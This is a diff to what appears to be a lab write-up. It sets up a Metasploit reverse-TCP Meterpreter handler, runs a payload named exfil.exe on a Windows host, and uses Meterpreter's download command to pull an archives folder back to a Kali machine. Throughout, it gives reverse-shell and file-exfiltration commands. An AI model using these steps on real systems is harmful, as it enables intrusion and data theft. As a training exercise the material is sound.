@@ -255,5 +255,30 @@ set payload windows/x64/meterpreter/reverse_tcp
 set LHOST 10.0.17.41
 set LPORT 5555
 set ExitOnSession false
+
 exploit -j
 ```
+3. Run the payload on window in order to start a session on Meterpreter 
+```
+.\exfil.exe 
+```
+Enter the new session on kali 
+```
+sessions -1 
+sessions -i 1
+```
+
+### Part B: File Exfiltration 
+---
+1. Use the following command in the session in order to download the archive from `C:\temp\`
+```
+# double backslashes because meterpreter interprets "\" as an escape character
+download -r C:\\temp\\archives /home/champuser/Desktop/
+```
+2. Verify on another terminal on kali that the files transferred to your Kali server 
+```
+ls -la ~/Desktop/
+```
+Screenshot of extracted archives: 
+
+<img width="766" height="212" alt="image" src="https://github.com/user-attachments/assets/b6e1fc31-e533-46b3-9147-12d8b3ffbe94" />
